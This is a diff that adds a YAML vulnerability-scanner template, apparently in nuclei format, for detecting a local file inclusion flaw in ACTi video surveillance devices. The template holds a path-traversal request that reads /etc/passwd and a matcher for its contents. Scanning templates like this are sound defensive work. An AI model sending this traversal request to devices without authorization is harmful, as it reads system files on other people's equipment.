@@ -1,0 +1,36 @@
+id: acti-video-lfi
+name: ACTi-Video Monitoring - Local File Inclusion
+author: DhiyaneshDk
+severity: high
+description: ACTI video surveillance has loopholes in reading any files
+tags:
+- acti
+- lfi
+- iot
+- video
+- monitoring
+- vuln
+- nuclei
+references:
+- https://www.cnblogs.com/hmesed/p/16292252.html
+info:
+  cwe-id: CWE-23
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /images/../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: word
+    part: header
+    words:
+    - application/octet-stream
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
